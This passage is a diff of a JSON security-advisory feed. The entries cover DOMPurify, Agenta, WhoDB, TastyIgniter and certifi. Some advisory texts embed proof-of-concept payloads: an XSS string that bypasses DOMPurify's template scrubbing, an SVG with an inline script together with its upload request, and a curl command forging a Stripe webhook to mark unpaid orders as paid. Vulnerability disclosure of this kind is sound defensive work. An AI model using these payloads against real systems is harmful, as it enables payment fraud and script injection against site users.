2872):\n\n   ```ts\n   if (\n     SAFE_FOR_TEMPLATES &&\n     regExpTest(EXPRESSIONS.TMPL_MARKER_SERIALIZED, serializedHTML)\n   ) {\n     _scrubOwnCharacterData(body);\n     serializedHTML = WHOLE_DOCUMENT ? body.outerHTML : body.innerHTML;\n   }\n   ```\n\n   with `TMPL_MARKER_SERIALIZED = /{{|}}|\\${|<%|%>|&lt;%|%&gt;/` in `src/regexp.ts`.\n\nInput:\n\n```html\n<form><div>{</form><form>{constructor.constructor('alert(1)')()}</form>}\n```\n\nStep 1, first parse (inside DOMPurify). `</form>` clears the parser's form element pointer while the `<div>` is still open, so the second `<form>` is accepted as a child of the `<div>`. The tree has three separate text nodes, `{`, `{…}` and `}`, with an element between them. No single text node contains `{{` or `}}`, so the per-node scrub does nothing.\n\nStep 2, serialization:\n\n```html\n<form><div>{<form>{constructor.constructor('alert(1)')()}</form>}</div></form>\n```\n\nThe string contains no `{{` or `}}` (a `<form>` tag sits between the braces), so `TMPL_MARKER_SERIALIZED` does not match and the post-serialization scrub is skipped. Even if it ran, it works on the same tree, where the fragments are separate text nodes.\n\nStep 3, second parse (in the consumer). W",
-      "publishedAt": "2026-12-03T23:56:52Z",
-      "updatedAt": "2026-12-03T23:56:53Z",
-      "url": "https://github.com/advisories/GHSA-hrxw-jjj6-2g2j",
-      "references": [
-        "https://github.com/cure53/DOMPurify/security/advisories/GHSA-hrxw-jjj6-2g2j",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-144292",
-        "https://github.com/cure53/DOMPurify/pull/1744",
-        "https://github.com/cure53/DOMPurify/commit/d05b24333a25f6f2e949493749523563f15230e2",
-        "https://github.com/cure53/DOMPurify/releases/tag/3.5.0",
-        "https://github.com/advisories/GHSA-hrxw-jjj6-2g2j"
-      ],
-      "patchUrls": [
-        "https://github.com/cure53/DOMPurify/pull/1744",
-        "https://github.com/cure53/DOMPurify/commit/d05b24333a25f6f2e949493749523563f15230e2"
-      ],
-      "packages": [
-        {
-          "ecosystem": "npm",
-          "name": "dompurify",
-          "lt": "3.5.0",
-          "id": "CVE-2026-144292",
-          "ghsaId": "GHSA-hrxw-jjj6-2g2j",
-          "cve": "CVE-2026-144292",
-          "cwe": "CWE-79",
-          "sev": "high",
-          "note": "DOMPurify SAFE_FOR_TEMPLATES bypass: nested <form> makes a template expression reassemble when sanitized output is reparsed"
-        }
-      ],
-      "kev": false,
-      "epss": 0
-    },
-    {
       "id": "GHSA-xj2x-f8qw-37mr",
       "ghsaId": "GHSA-xj2x-f8qw-37mr",
       "cve": null,
@@ -38029,83 +38320,6 @@
           "cwe": "CWE-367",
           "sev": "medium",
           "note": "OTS Redis storage backend allows non-atomic one-time secret retrieval under concurrent requests"
-        }
-      ],
-      "kev": false,
-      "epss": 0
-    },
-    {
-      "id": "CVE-2026-142652",
-      "ghsaId": "GHSA-96p7-33vc-xgf2",
-      "cve": "CVE-2026-142652",
-      "cwe": "CWE-89",
-      "sev": "high",
-      "summary": "Agenta: SQL injection in tracing full-text content filter",
-      "description": "### Impact\n\nThe full-text `content` filter used by the span query endpoint (`POST /api/spans/query`) inserted the user-supplied search term into the SQL query without parameter binding or escaping. A single quote in the search term ends the SQL string literal, and the rest of the term runs as SQL.\n\nAny authenticated user who can view spans in their own project can send this filter. The query runs against the tracing database, so an attacker can read tracing data from every project and every tenant, including other tenants' traces and spans. The attacker reads the data blind, for example through boolean or timing conditions.\n\nThe tracing data is stored in a separate Postgres database. Users, API keys and secrets are stored in a different database, and this query cannot reach them.\n\n### Affected code\n\n`api/oss/src/dbs/postgres/tracing/utils.py`, function `_handle_fts_field`.\n\n### Patches\n\nThe issue is fixed in version 0.122.5. The search term is now passed to `websearch_to_tsquery` as a bound query parameter. A regression test covers quoted and SQL-like search terms.\n\n### Workarounds\n\nThere is no workaround. Upgrade to 0.122.5 or later. Self-hosted operators can reduce the impact by running the API with a database role that is not a superuser and that has access only to the Agenta databases.\n\n### Credits\n\nReported by Lee Zhi Yang ([@Xeraaaaaaa](https://github.com/Xeraaaaaaa)).",
-      "publishedAt": "2026-12-03T17:59:37Z",
-      "updatedAt": "2026-12-03T17:59:38Z",
-      "url": "https://github.com/advisories/GHSA-96p7-33vc-xgf2",
-      "references": [
-        "https://github.com/Agenta-AI/agenta/security/advisories/GHSA-96p7-33vc-xgf2",
-        "https://github.com/Agenta-AI/agenta/pull/7529",
-        "https://github.com/Agenta-AI/agenta/commit/345d6d3e22bc0ece92ebefdf11d8e453c658e51c",
-        "https://github.com/Agenta-AI/agenta/releases/tag/v0.122.5",
-        "https://github.com/advisories/GHSA-96p7-33vc-xgf2"
-      ],
-      "patchUrls": [
-        "https://github.com/Agenta-AI/agenta/pull/7529",
-        "https://github.com/Agenta-AI/agenta/commit/345d6d3e22bc0ece92ebefdf11d8e453c658e51c"
-      ],
-      "packages": [
-        {
-          "ecosystem": "pip",
-          "name": "agenta",
-          "lt": "0.122.5",
-          "id": "CVE-2026-142652",
-          "ghsaId": "GHSA-96p7-33vc-xgf2",
-          "cve": "CVE-2026-142652",
-          "cwe": "CWE-89",
-          "sev": "high",
-          "note": "Agenta: SQL injection in tracing full-text content filter"
-        }
-      ],
-      "kev": false,
-      "epss": 0
-    },
-    {
-      "id": "CVE-2026-142651",
-      "ghsaId": "GHSA-2mwr-p8j5-rm33",
-      "cve": "CVE-2026-142651",
-      "cwe": "CWE-73",
-      "sev": "high",
-      "summary": "WhoDB: Unauthenticated host file read through forged profile trust",
-      "description": "## Summary\n\nWhoDB accepted a client-controlled `IsProfile` flag from legacy Bearer and `Token` cookie credentials. Setting this flag to `true` allowed an unauthenticated requester to pass arbitrary advanced MySQL connection options, including `allowAllFiles=true`, to `go-sql-driver/mysql`.\n\nAn attacker who can reach WhoDB and operate a MySQL server reachable from the WhoDB host can make the driver answer a `LOAD DATA LOCAL INFILE` request with a file from the WhoDB host. Files are limited to those readable by the WhoDB process, and their contents are sent to the attacker-controlled MySQL server.\n\nThis is a bypass of the trust boundary introduced while remediating CVE-2025-24787 / GHSA-c7w4-9wv8-7x7c. It has a distinct root cause and affected-version range, so it is tracked separately.\n\n## Affected path\n\nThe legacy credential middleware decoded attacker-supplied JSON directly into `Credentials`, including `IsProfile`. Inline credentials skipped server-side profile resolution, so the attacker-supplied trust flag survived.\n\nWhen `IsProfile` was true, the shared GORM connection parser copied otherwise-unrecognized advanced options into the MySQL DSN. This allowed `allowAllFiles=true` to enable unrestricted handling of MySQL `LOCAL INFILE` requests.\n\nThe attack does not require a WhoDB account, an existing session, a CSRF token, or user interaction.\n\n## Maintainer validation\n\nThe maintainers reproduced the complete data path against the vulnerable code:\n\n1. An unauthenticated Bearer credential containing `IsProfile: true` and `allowAllFiles: true` was accepted.\n2. `allowAllFiles` reached the MySQL driver configuration.\n3. A controlled MySQL server requested a chosen local file and received its contents byte-for-byte.\n\nThe issue is confirmed in releases through `0.131.0`. The vulnerable profile-option path first appears in `0.47.0`.\n\n## Impact\n\nThis permits unauthenticated disclosure of files readable by the WhoDB process. Depending on deployment configuration, those files may include application configuration, environment-backed secrets, database credentials, API keys, or other host data.\n\n## Remediation\n\nCommit `06d0670caeffee82bef5b1c9721ae1ccc39cbbcd` fixes the reported route by:\n\n- clearing client-supplied `IsProfile` before any credential processing;\n- restoring profile trust only through server-side saved-profile resolution; and\n- restricting client overrides of stored profiles to supported database selection, preventing connection targets, secrets, TLS p",
-      "publishedAt": "2026-12-03T17:52:26Z",
-      "updatedAt": "2026-12-03T17:52:28Z",
-      "url": "https://github.com/advisories/GHSA-2mwr-p8j5-rm33",
-      "references": [
-        "https://github.com/clidey/whodb/security/advisories/GHSA-2mwr-p8j5-rm33",
-        "https://github.com/clidey/whodb/commit/06d0670caeffee82bef5b1c9721ae1ccc39cbbcd",
-        "https://github.com/clidey/whodb/commit/cf6828f1a57fda2ef7889a9e755cc2dffc4b3516",
-        "https://github.com/clidey/whodb/releases/tag/0.134.0",
-        "https://github.com/advisories/GHSA-2mwr-p8j5-rm33"
-      ],
-      "patchUrls": [
-        "https://github.com/clidey/whodb/commit/06d0670caeffee82bef5b1c9721ae1ccc39cbbcd",
-        "https://github.com/clidey/whodb/commit/cf6828f1a57fda2ef7889a9e755cc2dffc4b3516"
-      ],
-      "packages": [
-        {
-          "ecosystem": "go",
-          "name": "github.com/clidey/whodb/core",
-          "ge": "0.0.0-20250216100606-65ab5cd3ca8f",
-          "lt": "0.0.0-20260929145727-cf6828f1a57f",
-          "id": "CVE-2026-142651",
-          "ghsaId": "GHSA-2mwr-p8j5-rm33",
-          "cve": "CVE-2026-142651",
-          "cwe": "CWE-73",
-          "sev": "high",
-          "note": "WhoDB: Unauthenticated host file read through forged profile trust"
         }
       ],
       "kev": false,
@@ -39182,42 +39396,6 @@
           "cwe": "CWE-1336",
           "sev": "critical",
           "note": "TastyIgniter mail template editor allows remote code execution via server-side template injection"
-        }
-      ],
-      "kev": false,
-      "epss": 0
-    },
-    {
-      "id": "CVE-2026-69177",
-      "ghsaId": "GHSA-mqg7-fw3f-mhp7",
-      "cve": "CVE-2026-69177",
-      "cwe": "CWE-1395",
-      "sev": "medium",
-      "summary": "TastyIgniter allows stored XSS via file upload",
-      "description": "### Summary\nStored XSS via uploading SVG files \n\n### Details\nIt is possible to upload SVG files that contains XSS.\n\n### PoC\n\n- login as admin\n- create the following SVG file\n\n```\n<svg xmlns=\"http://www.w3.org/2000/svg\" width=\"400\" height=\"400\" viewBox=\"0 0 124 124\" fill=\"none\">\n<rect width=\"124\" height=\"124\" rx=\"24\" fill=\"#000000\"/>\n   <script type=\"text/javascript\">  \n      alert(1);\n   </script>\n</svg>\n```  \n\n- upload the SVG file in media manager\n\n```\nPOST /admin/media_manager HTTP/1.1\nHost: localhost:8888\nContent-Length: 514\nsec-ch-ua-platform: \"Linux\"\nX-CSRF-TOKEN: 2vv3ZKpvfj2SkbbJzqmf8G053mNXqPLktxqd5eMx\nCache-Control: no-cache\nAccept-Language: en-US,en;q=0.9\nsec-ch-ua: \"Not-A.Brand\";v=\"24\", \"Chromium\";v=\"146\"\nsec-ch-ua-mobile: ?0\nX-IGNITER-FILEUPLOAD: mediamanager\nX-Requested-With: XMLHttpRequest\nUser-Agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/146.0.0.0 Safari/537.36\nAccept: application/json\nContent-Type: multipart/form-data; boundary=----WebKitFormBoundaryc7RU1N0XsTAvSLFw\nOrigin: http://localhost:8888\nSec-Fetch-Site: same-origin\nSec-Fetch-Mode: cors\nSec-Fetch-Dest: empty\nReferer: http://localhost:8888/admin/media_manager\nAccept-Encoding: gzip, deflate, br\nCookie: laravel_session=eyJpdiI6IkxRY3hrdXkyY01mN3RONXZwNjlDRnc9PSIsInZhbHVlIjoibkZSNHNWWW5hTDZtWXpIbmdnUkM0aFJZZFJRM2V5czVXWUd6TkxwUVFhUUplVGNuY3B5Z1NKZk9TMlc1R1c3akhoakpaUE9MM0ZUcW5tclBtZi80ZXExR3hpUm5hOU40UDl0NWNSWUpNUmNmU043Qmx4aEk4ZWxQQnZUanBPUHoiLCJtYWMiOiI5YmRkMGQ0M2I5M2EzYzRmNGJjOGU5ODhkY2M2MmU1MmI0ODYzYjc5YjQ2OTIzY2Y2NDJiZTRhZDBmOTQyNDUwIiwidGFnIjoiIn0%3D; remember_igniter-admin_d89cc32487145546aea44c0efb53f29c32adfc35=eyJpdiI6InF4RFZUdStuQkY0cGRLU2s4NUFiQ1E9PSIsInZhbHVlIjoiUjMyRUp6UGI3ZFRsL0dhY3pDSUhtMDJaY3Y5bXZ6SFlkQVR5MzZzdGZOT2ZRdExFQ1FJRUh5NDVmQlV0d0tNUXRackcxbTh0YWcxbHphV3dmTVdrNjR5aExhdzZUUFdLQ1JsSEhiMUlZRE1IblBuTFhmdVJWZFc5bFpicU4vS1BUZDh5OGRUMERTU1dsOEdnZVp0bXNpUFI5ZWFPM29RaGl3czU0cnlKczFsN0U4OGFnRWNjREM3aWFSRUtaYTVVTkRmSkV4RXlzZGRiK3RRcGVmOVk2dG1ud0NBaXVFTDRHRVM0Nk9MWDNaUT0iLCJtYWMiOiJiZjA3OGVhMjZlZjQ5ZDczNDkxYmQ3NDBmYWFmNGI5NjNkZDFkMmI0ODAwMTU2MmE5MjMwNjJlMzU0OGM1ODg5IiwidGFnIjoiIn0%3D; XSRF-TOKEN=eyJpdiI6Ilp1alI5YUpNZnMzL2V0NEZiUm9wemc9PSIsInZhbHVlIjoiN1lhL2RhVG05MGtab2paOS90ZHJuQVdmUHNmbFRlbUpaekVKZUlxWnQyOWRYbm5IWENzMmJFZ0QvNjlNRnNjMnFHM3B1bGZJWVcyeXMxWG1sWW4rWnNiRFFVcXk2U3BFbHBDYWF4SnlFSE5rLzZ1QWFxem9mTHo3NER0eDVKUXEiLCJtYWMiOiI3ZThlOTEzZjY1MjdmNDc5NDY5MWU3MmRjOWU5ZTdjYTNjODQyOTllZjg3YWNiZTdhNTAzNjhmZmM0NTUyYTI0IiwidGFnIjoiIn0%3D; t",
-      "publishedAt": "2026-11-25T21:52:15Z",
-      "updatedAt": "2026-11-25T21:52:16Z",
-      "url": "https://github.com/advisories/GHSA-mqg7-fw3f-mhp7",
-      "references": [
-        "https://github.com/tastyigniter/TastyIgniter/security/advisories/GHSA-mqg7-fw3f-mhp7",
-        "https://github.com/tastyigniter/core/commit/c6f99d7f47d20c144721c7a1044213f52c9b570f",
-        "https://github.com/tastyigniter/core/releases/tag/v4.3.1",
-        "https://github.com/advisories/GHSA-mqg7-fw3f-mhp7"
-      ],
-      "patchUrls": [
-        "https://github.com/tastyigniter/core/commit/c6f99d7f47d20c144721c7a1044213f52c9b570f"
-      ],
-      "packages": [
-        {
-          "ecosystem": "composer",
-          "name": "tastyigniter/tastyigniter",
-          "lt": "4.3.1",
-          "id": "CVE-2026-69177",
-          "ghsaId": "GHSA-mqg7-fw3f-mhp7",
-          "cve": "CVE-2026-69177",
-          "cwe": "CWE-1395",
-          "sev": "medium",
-          "note": "TastyIgniter allows stored XSS via file upload"
         }
       ],
       "kev": false,
@@ -42109,6 +42287,41 @@
       "epss": 0.0037
     },
     {
+      "id": "CVE-2026-69180",
+      "ghsaId": "GHSA-v7c9-gjc9-fv7g",
+      "cve": "CVE-2026-69180",
+      "cwe": "CWE-345",
+      "sev": "high",
+      "summary": "TastyIgniter: Forged Webhook Payload Leads to Order Fraud Without Payment",
+      "description": "# Security Advisory: Forged Webhook Payload Leads to Order Fraud Without Payment\n\n## Summary\n\n| Field | Details |\n|---|---|\n| **Package** | `tastyigniter/ti-ext-payregister` |\n| **Affected File** | `src/Payments/Stripe.php` — `getWebhookPayload()` (lines 741–754) |\n| **Affected Versions** | All current versions (tested on v4.2.1) |\n| **CWE** | [CWE-345 — Insufficient Verification of Data Authenticity](https://cwe.mitre.org/data/definitions/345.html) |\n| **Reported** | 2026-04-20 |\n\n---\n\n## Description\n\nThe Stripe payment gateway webhook handler accepts forged webhook payloads **without signature verification** when the webhook secret is not configured. Because the webhook secret is an optional field (not enforced by validation), an unauthenticated attacker can send a crafted `payment_intent.succeeded` webhook to mark any order as paid without making an actual payment.\n\n---\n\n## Root Cause\n\nIn `src/Payments/Stripe.php`:\n\n```php\nprotected function getWebhookPayload(): array\n{\n    if (!$webhookSecret = $this->getWebhookSecret()) {\n        // No webhook secret configured → payload accepted WITHOUT any verification\n        return json_decode(request()->getContent(), true);\n    }\n\n    // Signature is only verified when the webhook secret IS configured\n    $event = Webhook::constructEvent(\n        request()->getContent(),\n        request()->header('stripe-signature'),\n        $webhookSecret,\n    );\n\n    return $event->toArray();\n}\n```\n\nWhen no webhook secret is set, the handler returns the raw, unverified request body directly. The webhook secret fields (`test_webhook_secret` / `live_webhook_secret`) are **optional** in the admin payment settings form — only the Publishable Key and Secret Key are enforced by validation.\n\nAdditionally, the webhook endpoint is explicitly excluded from CSRF protection in `Extension.php` (line 161):\n\n```php\nVerifyCsrfToken::except(['ti_payregister/*']);\n```\n\nThis means the endpoint is both **unauthenticated** and **CSRF-exempt**, making it trivially exploitable from any external origin.\n\n---\n\n## Proof of Concept\n\n### Step 1 — Confirm the webhook secret is not configured\n\nNavigate to `/admin/payments/edit/stripe`. The **Test Webhook Secret** and **Live Webhook Secret** fields are empty by default and not required.\n\n### Step 2 — Send a forged webhook\n\n```bash\ncurl -X POST https://[target]/ti_payregister/stripe_webhook/handle \\\n  -H \"Content-Type: application/json\" \\\n  -d '{\n    \"type\": \"payment_intent.succeeded\",\n    \"data\": {\n      \"ob",
+      "publishedAt": "2026-12-03T00:38:15Z",
+      "updatedAt": "2026-12-03T00:38:16Z",
+      "url": "https://github.com/advisories/GHSA-v7c9-gjc9-fv7g",
+      "references": [
+        "https://github.com/tastyigniter/TastyIgniter/security/advisories/GHSA-v7c9-gjc9-fv7g",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-69180",
+        "https://github.com/tastyigniter/TastyIgniter/releases/tag/v4.3.1",
+        "https://github.com/advisories/GHSA-v7c9-gjc9-fv7g"
+      ],
+      "patchUrls": [],
+      "packages": [
+        {
+          "ecosystem": "composer",
+          "name": "tastyigniter/ti-ext-payregister",
+          "ge": "4.0.0",
+          "lt": "4.3.1",
+          "id": "CVE-2026-69180",
+          "ghsaId": "GHSA-v7c9-gjc9-fv7g",
+          "cve": "CVE-2026-69180",
+          "cwe": "CWE-345",
+          "sev": "high",
+          "note": "TastyIgniter: Forged Webhook Payload Leads to Order Fraud Without Payment"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0036
+    },
+    {
       "id": "CVE-2026-54263",
       "ghsaId": "GHSA-23m2-mghx-vqmf",
       "cve": "CVE-2026-54263",
@@ -42225,35 +42438,35 @@
       "epss": 0.0036
     },
     {
-      "id": "CVE-2026-69180",
-      "ghsaId": "GHSA-v7c9-gjc9-fv7g",
-      "cve": "CVE-2026-69180",
-      "cwe": "CWE-345",
-      "sev": "high",
-      "summary": "TastyIgniter: Forged Webhook Payload Leads to Order Fraud Without Payment",
-      "description": "# Security Advisory: Forged Webhook Payload Leads to Order Fraud Without Payment\n\n## Summary\n\n| Field | Details |\n|---|---|\n| **Package** | `tastyigniter/ti-ext-payregister` |\n| **Affected File** | `src/Payments/Stripe.php` — `getWebhookPayload()` (lines 741–754) |\n| **Affected Versions** | All current versions (tested on v4.2.1) |\n| **CWE** | [CWE-345 — Insufficient Verification of Data Authenticity](https://cwe.mitre.org/data/definitions/345.html) |\n| **Reported** | 2026-04-20 |\n\n---\n\n## Description\n\nThe Stripe payment gateway webhook handler accepts forged webhook payloads **without signature verification** when the webhook secret is not configured. Because the webhook secret is an optional field (not enforced by validation), an unauthenticated attacker can send a crafted `payment_intent.succeeded` webhook to mark any order as paid without making an actual payment.\n\n---\n\n## Root Cause\n\nIn `src/Payments/Stripe.php`:\n\n```php\nprotected function getWebhookPayload(): array\n{\n    if (!$webhookSecret = $this->getWebhookSecret()) {\n        // No webhook secret configured → payload accepted WITHOUT any verification\n        return json_decode(request()->getContent(), true);\n    }\n\n    // Signature is only verified when the webhook secret IS configured\n    $event = Webhook::constructEvent(\n        request()->getContent(),\n        request()->header('stripe-signature'),\n        $webhookSecret,\n    );\n\n    return $event->toArray();\n}\n```\n\nWhen no webhook secret is set, the handler returns the raw, unverified request body directly. The webhook secret fields (`test_webhook_secret` / `live_webhook_secret`) are **optional** in the admin payment settings form — only the Publishable Key and Secret Key are enforced by validation.\n\nAdditionally, the webhook endpoint is explicitly excluded from CSRF protection in `Extension.php` (line 161):\n\n```php\nVerifyCsrfToken::except(['ti_payregister/*']);\n```\n\nThis means the endpoint is both **unauthenticated** and **CSRF-exempt**, making it trivially exploitable from any external origin.\n\n---\n\n## Proof of Concept\n\n### Step 1 — Confirm the webhook secret is not configured\n\nNavigate to `/admin/payments/edit/stripe`. The **Test Webhook Secret** and **Live Webhook Secret** fields are empty by default and not required.\n\n### Step 2 — Send a forged webhook\n\n```bash\ncurl -X POST https://[target]/ti_payregister/stripe_webhook/handle \\\n  -H \"Content-Type: application/json\" \\\n  -d '{\n    \"type\": \"payment_intent.succeeded\",\n    \"data\": {\n      \"ob",
-      "publishedAt": "2026-12-03T00:38:15Z",
-      "updatedAt": "2026-12-03T00:38:16Z",
-      "url": "https://github.com/advisories/GHSA-v7c9-gjc9-fv7g",
+      "id": "CVE-2026-144304",
+      "ghsaId": "GHSA-6q48-6c7w-9gw2",
+      "cve": "CVE-2026-144304",
+      "cwe": "CWE-295",
+      "sev": "critical",
+      "summary": "certifi bundles emSign root CAs with compromised intermediate CA keys",
+      "description": "Certifi versions before 2026.10.18 include the `emSign ECC Root CA - G3` root certificate in their bundled CA store. Eight eMudhra intermediate CA certificates that chain to this root have compromised private keys and the CA has revoked them. \n\nAn attacker with one of the compromised keys can issue valid-looking certificates for any hostname. If the attacker is also on-path, they can intercept or modify TLS traffic from clients that trust the certifi bundle. Examples include `requests`, `urllib3` and `pip`, and the Python.org macOS installer.\n\nCertifi 2026.10.18 removed all emSign roots from the bundle. Certifi 2026.10.19 restored the emSign roots that are not affected. Upgrade to 2026.10.19 or later, and rebuild container images that vendor certifi.",
+      "publishedAt": "2026-10-20T19:35:05Z",
+      "updatedAt": "2026-12-03T17:53:23Z",
+      "url": "https://github.com/advisories/GHSA-6q48-6c7w-9gw2",
       "references": [
-        "https://github.com/tastyigniter/TastyIgniter/security/advisories/GHSA-v7c9-gjc9-fv7g",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-69180",
-        "https://github.com/tastyigniter/TastyIgniter/releases/tag/v4.3.1",
-        "https://github.com/advisories/GHSA-v7c9-gjc9-fv7g"
+        "https://github.com/certifi/python-certifi/security/advisories/GHSA-6q48-6c7w-9gw2",
+        "https://discuss.python.org/t/information-for-python-users-regarding-emudhra-emsign-ca-certificate-security-incident/109576",
+        "https://emudhra.we-have-a-problem.com",
+        "https://github.com/advisories/GHSA-6q48-6c7w-9gw2"
       ],
       "patchUrls": [],
       "packages": [
         {
-          "ecosystem": "composer",
-          "name": "tastyigniter/ti-ext-payregister",
-          "ge": "4.0.0",
-          "lt": "4.3.1",
-          "id": "CVE-2026-69180",
-          "ghsaId": "GHSA-v7c9-gjc9-fv7g",
-          "cve": "CVE-2026-69180",
-          "cwe": "CWE-345",
-          "sev": "high",
-          "note": "TastyIgniter: Forged Webhook Payload Leads to Order Fraud Without Payment"
+          "ecosystem": "pip",
+          "name": "certifi",
+          "ge": "2019.03.09",
+          "lt": "2026.10.18",
+          "id": "CVE-2026-144304",
+          "ghsaId": "GHSA-6q48-6c7w-9gw2",
+          "cve": "CVE-2026-144304",
+          "cwe": "CWE-295",
+          "sev": "critical",
+          "note": "certifi bundles emSign root CAs with compromised intermediate CA keys"
         }
       ],
       "kev": false,
@@ -42846,41 +43059,6 @@
           "cwe": "CWE-79",
           "sev": "medium",
           "note": "Duplicate Advisory: SAFE_FOR_TEMPLATES bypass: template expressions reassemble when sanitized output is reparsed (nested <form> and orphaned end tags)"
-        }
-      ],
-      "kev": false,
-      "epss": 0
-    },
-    {
-      "id": "CVE-2026-144304",
-      "ghsaId": "GHSA-6q48-6c7w-9gw2",
-      "cve": "CVE-2026-144304",
-      "cwe": "CWE-295",
-      "sev": "critical",
-      "summary": "certifi bundles emSign root CAs with compromised intermediate CA keys",
-      "description": "Certifi versions before 2026.10.18 include the `emSign ECC Root CA - G3` root certificate in their bundled CA store. Eight eMudhra intermediate CA certificates that chain to this root have compromised private keys and the CA has revoked them. \n\nAn attacker with one of the compromised keys can issue valid-looking certificates for any hostname. If the attacker is also on-path, they can intercept or modify TLS traffic from clients that trust the certifi bundle. Examples include `requests`, `urllib3` and `pip`, and the Python.org macOS installer.\n\nCertifi 2026.10.18 removed all emSign roots from the bundle. Certifi 2026.10.19 restored the emSign roots that are not affected. Upgrade to 2026.10.19 or later, and rebuild container images that vendor certifi.",
-      "publishedAt": "2026-10-20T19:35:05Z",
-      "updatedAt": "2026-12-03T17:53:23Z",
-      "url": "https://github.com/advisories/GHSA-6q48-6c7w-9gw2",
-      "references": [
-        "https://github.com/certifi/python-certifi/security/advisories/GHSA-6q48-6c7w-9gw2",
-        "https://discuss.python.org/t/information-for-python-users-regarding-emudhra-emsign-ca-certificate-security-incident/109576",
-        "https://emudhra.we-have-a-problem.com",
-        "https://github.com/advisories/GHSA-6q48-6c7w-9gw2"
-      ],
-      "patchUrls": [],
-      "packages": [
-        {
-          "ecosystem": "pip",
-          "name": "certifi",
-          "ge": "2019.03.09",
-          "lt": "2026.10.18",
-          "id": "CVE-2026-144304",
-          "ghsaId": "GHSA-6q48-6c7w-9gw2",
-          "cve": "CVE-2026-144304",
-          "cwe": "CWE-295",
-          "sev": "critical",
-          "note": "certifi bundles emSign root CAs with compromised intermediate CA keys"
         }
       ],
       "kev": false,
